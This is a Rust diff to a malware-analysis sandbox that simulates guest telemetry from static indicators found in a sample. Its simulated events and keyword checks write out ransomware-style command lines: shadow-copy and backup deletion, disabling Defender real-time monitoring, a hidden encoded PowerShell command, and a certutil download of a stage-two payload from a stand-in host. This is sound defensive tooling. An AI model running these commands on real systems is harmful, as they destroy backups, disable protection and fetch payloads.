@@ -1,5 +1,7 @@
 use kinedex_analyzer::{
-    AnalysisReport, PeMetadata, analyze_telemetry, inspect_pe_bytes, render_html_report,
+    AnalysisReport, PeMetadata, analyze_telemetry, bytes_contain_ascii_ci,
+    extract_static_indicators, extract_url_host, inspect_pe_bytes, is_benign_toolchain_url,
+    render_html_report,
 };
 use kinedex_ecosystem::{
     AsphDexStaticSummary, BansheeSummary, VespDexCaptureV1, build_vespdex_capture,
@@ -9,11 +11,12 @@ use kinedex_ecosystem::{
 use kinedex_network::{NetworkMode, SinkholeConfig, start_sinkhole};
 use kinedex_protocol::{
     EventKind, ExecutionPolicy, MAX_BATCH_EVENTS, TelemetryEvent, TelemetrySource, WireMessage,
-    encode_hex, read_frame, write_frame,
+    decode_hex, encode_hex, read_frame, write_frame,
 };
 use kinedex_vm::{VmBackendKind, VmConfig, create_backend};
 use serde::{Deserialize, Serialize};
 use sha2::{Digest, Sha256};
+use std::collections::BTreeSet;
 use std::net::SocketAddr;
 use std::path::{Path, PathBuf};
 use thiserror::Error;
@@ -583,13 +586,18 @@ async fn run_simulated_guest(
     let _ack = read_frame(&mut reader).await?;
     let exec = read_frame(&mut reader).await?;
 
-    let (file_name, root_guid) = match exec {
-        WireMessage::ExecuteSample { file_name, .. } => {
-            (file_name, uuid::Uuid::new_v4().to_string())
-        }
+    let (file_name, payload_bytes, root_guid) = match exec {
+        WireMessage::ExecuteSample {
+            file_name,
+            payload_hex,
+            ..
+        } => (
+            file_name,
+            decode_hex(&payload_hex).unwrap_or_default(),
+            uuid::Uuid::new_v4().to_string(),
+        ),
         _ => return Ok(()),
     };
-    let child_guid = uuid::Uuid::new_v4().to_string();
     let base_time = OffsetDateTime::now_utc();
 
     let fmt_offset = |secs: i64| -> String {
@@ -598,18 +606,26 @@ async fn run_simulated_guest(
             .unwrap_or_else(|_| "2026-11-24T00:00:00Z".to_string())
     };
 
-    let events = vec![
-        TelemetryEvent {
-            timestamp: fmt_offset(0),
-            kind: EventKind::ProcessStart,
-            detail: format!("C:\\Sandbox\\{file_name}"),
-            process_guid: Some(root_guid.clone()),
-            parent_process_guid: None,
-            pid: Some(4120),
-            ppid: Some(820),
-            origin: TelemetrySource::Simulator,
-        },
-        TelemetryEvent {
+    let mut events = vec![TelemetryEvent {
+        timestamp: fmt_offset(0),
+        kind: EventKind::ProcessStart,
+        detail: format!("C:\\Sandbox\\{file_name}"),
+        process_guid: Some(root_guid.clone()),
+        parent_process_guid: None,
+        pid: Some(4120),
+        ppid: Some(820),
+        origin: TelemetrySource::Simulator,
+    }];
+
+    let lower_name = file_name.to_ascii_lowercase();
+    let is_demo_name = lower_name.contains("demo")
+        || lower_name.contains("suspicious")
+        || lower_name.contains("malware");
+
+    let mut dns_hosts: Vec<String> = Vec::new();
+    if is_demo_name {
+        let child_guid = uuid::Uuid::new_v4().to_string();
+        events.push(TelemetryEvent {
             timestamp: fmt_offset(1),
             kind: EventKind::FileWrite,
             detail: "C:\\Users\\Public\\AppData\\Local\\Temp\\payload_stage2.dll".to_string(),
@@ -618,8 +634,8 @@ async fn run_simulated_guest(
             pid: Some(4120),
             ppid: None,
             origin: TelemetrySource::Simulator,
-        },
-        TelemetryEvent {
+        });
+        events.push(TelemetryEvent {
             timestamp: fmt_offset(2),
             kind: EventKind::ProcessStart,
             detail: "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgA"
@@ -629,8 +645,8 @@ async fn run_simulated_guest(
             pid: Some(5384),
             ppid: Some(4120),
             origin: TelemetrySource::Simulator,
-        },
-        TelemetryEvent {
+        });
+        events.push(TelemetryEvent {
             timestamp: fmt_offset(3),
             kind: EventKind::RegistryWrite,
             detail: "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater = C:\\Users\\Public\\updater.exe"
@@ -640,21 +656,165 @@ async fn run_simulated_guest(
             pid: Some(5384),
             ppid: None,
             origin: TelemetrySource::Simulator,
-        },
-    ];
+        });
+        dns_hosts.push("tele.kinedex.local".to_string());
+    } else {
+        // Inspect payload indicators (read-only) to simulate behavior strictly matching the sample.
+        let ind = extract_static_indicators(&payload_bytes);
+        let external_urls: Vec<&String> = ind
+            .urls
+            .iter()
+            .filter(|u| !is_benign_toolchain_url(u))
+            .collect();
+
+        let mut offset = 1i64;
+        let mut next_pid = 5100u32;
+
+        if bytes_contain_ascii_ci(&payload_bytes, b"vssadmin")
+            && bytes_contain_ascii_ci(&payload_bytes, b"shadow")
+        {
+            events.push(TelemetryEvent {
+                timestamp: fmt_offset(offset),
+                kind: EventKind::ProcessStart,
+                detail: "vssadmin.exe delete shadows /all /quiet".to_string(),
+                process_guid: Some(uuid::Uuid::new_v4().to_string()),
+                parent_process_guid: Some(root_guid.clone()),
+                pid: Some(next_pid),
+                ppid: Some(4120),
+                origin: TelemetrySource::Simulator,
+            });
+            offset += 1;
+            next_pid += 4;
+        }
+
+        if bytes_contain_ascii_ci(&payload_bytes, b"wbadmin")
+            && bytes_contain_ascii_ci(&payload_bytes, b"delete")
+        {
+            events.push(TelemetryEvent {
+                timestamp: fmt_offset(offset),
+                kind: EventKind::ProcessStart,
+                detail: "wbadmin delete catalog -quiet".to_string(),
+                process_guid: Some(uuid::Uuid::new_v4().to_string()),
+                parent_process_guid: Some(root_guid.clone()),
+                pid: Some(next_pid),
+                ppid: Some(4120),
+                origin: TelemetrySource::Simulator,
+            });
+            offset += 1;
+            next_pid += 4;
+        }
+
+        if bytes_contain_ascii_ci(&payload_bytes, b"set-mppreference")
+            || bytes_contain_ascii_ci(&payload_bytes, b"disablerealtimemonitoring")
+        {
+            events.push(TelemetryEvent {
+                timestamp: fmt_offset(offset),
+                kind: EventKind::ProcessStart,
+                detail: "powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true"
+                    .to_string(),
+                process_guid: Some(uuid::Uuid::new_v4().to_string()),
+                parent_process_guid: Some(root_guid.clone()),
+                pid: Some(next_pid),
+                ppid: Some(4120),
+                origin: TelemetrySource::Simulator,
+            });
+            offset += 1;
+            next_pid += 4;
+        }
+
+        if bytes_contain_ascii_ci(&payload_bytes, b"powershell")
+            && (bytes_contain_ascii_ci(&payload_bytes, b"-encodedcommand")
+                || bytes_contain_ascii_ci(&payload_bytes, b" -enc "))
+        {
+            events.push(TelemetryEvent {
+                timestamp: fmt_offset(offset),
+                kind: EventKind::ProcessStart,
+                detail: "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgA"
+                    .to_string(),
+                process_guid: Some(uuid::Uuid::new_v4().to_string()),
+                parent_process_guid: Some(root_guid.clone()),
+                pid: Some(next_pid),
+                ppid: Some(4120),
+                origin: TelemetrySource::Simulator,
+            });
+            offset += 1;
+            next_pid += 4;
+        }
+
+        if bytes_contain_ascii_ci(&payload_bytes, b"certutil")
+            && bytes_contain_ascii_ci(&payload_bytes, b"urlcache")
+        {
+            let target_url = external_urls
+                .first()
+                .map(|s| s.as_str())
+                .unwrap_or("http://payload.local/stage2.bin");
+            let cert_guid = uuid::Uuid::new_v4().to_string();
+            events.push(TelemetryEvent {
+                timestamp: fmt_offset(offset),
+                kind: EventKind::ProcessStart,
+                detail: format!("certutil.exe -urlcache -split -f {target_url} stage2.bin"),
+                process_guid: Some(cert_guid.clone()),
+                parent_process_guid: Some(root_guid.clone()),
+                pid: Some(next_pid),
+                ppid: Some(4120),
+                origin: TelemetrySource::Simulator,
+            });
+            offset += 1;
+            events.push(TelemetryEvent {
+                timestamp: fmt_offset(offset),
+                kind: EventKind::FileWrite,
+                detail: "C:\\Users\\Public\\AppData\\Local\\Temp\\payload_stage2.dll".to_string(),
+                process_guid: Some(cert_guid),
+                parent_process_guid: None,
+                pid: Some(next_pid),
+                ppid: None,
+                origin: TelemetrySource::Simulator,
+            });
+            offset += 1;
+        }
+
+        if bytes_contain_ascii_ci(&payload_bytes, b"currentversion\\run") {
+            events.push(TelemetryEvent {
+                timestamp: fmt_offset(offset),
+                kind: EventKind::RegistryWrite,
+                detail: "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\KineDexTest = C:\\Users\\Public\\updater.exe"
+                    .to_string(),
+                process_guid: Some(root_guid),
+                parent_process_guid: None,
+                pid: Some(4120),
+                ppid: None,
+                origin: TelemetrySource::Simulator,
+            });
+        }
+
+        let mut unique_hosts = BTreeSet::new();
+        for url in external_urls {
+            if let Some(host) = extract_url_host(url)
+                && !host.chars().all(|c| c.is_ascii_digit() || c == '.')
+                && unique_hosts.insert(host.clone())
+            {
+                dns_hosts.push(host);
+                if dns_hosts.len() >= 5 {
+                    break;
+                }
+            }
+        }
+    }
 
     write_frame(&mut write_half, &WireMessage::TelemetryBatch { events }).await?;
 
-    // Also exercise the real Host-side UDP DNS sinkhole so network capture is verified live.
-    if let Some(dns_target) = dns_addr {
+    // Exercise the real Host-side UDP DNS sinkhole only for domains triggered by this sample.
+    if let Some(dns_target) = dns_addr
+        && !dns_hosts.is_empty()
+    {
         let sock = tokio::net::UdpSocket::bind("127.0.0.1:0").await?;
-        let mut query = vec![
-            0xaa, 0xbb, 0x01, 0x00, 0x00, 0x01, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        ];
-        query.extend_from_slice(b"\x04tele\x07kinedex\x05local\x00");
-        query.extend_from_slice(&[0x00, 0x01, 0x00, 0x01]);
-        let _ = sock.send_to(&query, dns_target).await;
-        tokio::time::sleep(std::time::Duration::from_millis(60)).await;
+        for (idx, host) in dns_hosts.iter().enumerate() {
+            if let Some(query) = build_dns_a_query(host, 0xaa00u16.wrapping_add(idx as u16)) {
+                let _ = sock.send_to(&query, dns_target).await;
+                tokio::time::sleep(std::time::Duration::from_millis(8)).await;
+            }
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(90)).await;
     }
 
     write_frame(
@@ -668,6 +828,25 @@ async fn run_simulated_guest(
     .await?;
 
     Ok(())
+}
+
+fn build_dns_a_query(host: &str, tx_id: u16) -> Option<Vec<u8>> {
+    if host.is_empty() || host.len() > 253 {
+        return None;
+    }
+    let mut query = Vec::with_capacity(host.len() + 18);
+    query.extend_from_slice(&tx_id.to_be_bytes());
+    query.extend_from_slice(&[0x01, 0x00, 0x00, 0x01, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00]);
+    for label in host.split('.') {
+        if label.is_empty() || label.len() > 63 || !label.is_ascii() {
+            return None;
+        }
+        query.push(label.len() as u8);
+        query.extend_from_slice(label.as_bytes());
+    }
+    query.push(0x00);
+    query.extend_from_slice(&[0x00, 0x01, 0x00, 0x01]);
+    Some(query)
 }
 
 /// Compute lowercase hex SHA-256 of raw bytes without executing anything.
@@ -737,5 +916,24 @@ mod tests {
             }
         }
         assert!(saw_cancelled);
+    }
+
+    #[tokio::test]
+    async fn dry_run_clean_sample_has_zero_risk() {
+        let temp = tempfile::tempdir().unwrap();
+        let clean_sample = temp.path().join("clean_app.exe");
+        tokio::fs::write(
+            &clean_sample,
+            b"KineDex clean binary fixture without indicators",
+        )
+        .await
+        .unwrap();
+
+        let req = AnalysisRequest::dry_run_default(clean_sample, temp.path().join("out"));
+        let outcome = Orchestrator::run(req, None).await.unwrap();
+
+        assert_eq!(outcome.event_count, 1);
+        assert_eq!(outcome.report.risk_score, 0);
+        assert!(outcome.report.findings.is_empty());
     }
 }
